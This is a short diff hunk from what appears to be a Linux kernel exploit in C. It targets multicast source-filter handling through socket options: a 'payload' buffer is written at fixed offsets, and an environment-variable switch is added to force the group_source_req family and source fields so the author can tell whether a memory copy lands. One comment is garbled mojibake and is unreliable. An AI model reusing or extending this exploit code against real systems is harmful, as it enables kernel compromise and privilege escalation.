@@ -2089,6 +2089,12 @@ static void stamp_waiter(void)
     /* 2157/★2190：family/interface 字段已在本函数开头写好，这里不再重复写
      * （重复写会把 STAMP_OFF(W_RIGHT) 的低 2 字节覆盖掉）。 */
     /* â2610: å IP_ADD_MEMBERSHIP å¥ç»ï¼å¦å ip_mc_source() ç´æ¥ -EADDRNOTAVAIL(99) */
+    if (getenv("G12_FAM2")) {   /* A256: 在所有 payload 写入之后，强制把 gsr_source 的 family/src 写回合法值
+                                 * ⇒ 用于判别 "-99/合法" 两种情况下拷贝是否落地；src 值由 G12_SRC32 指定 */
+        *(uint16_t *)(buf + 0x88) = AF_INET;
+        *(uint32_t *)(buf + 0x8c) = getenv("G12_SRC32")
+            ? (uint32_t)strtoul(getenv("G12_SRC32"), NULL, 0) : 0xdeadbeefUL;
+    }
     {
         struct sockaddr_in *_ga = (struct sockaddr_in *)(buf + 8);
         struct ip_mreq _mr; int _jr;
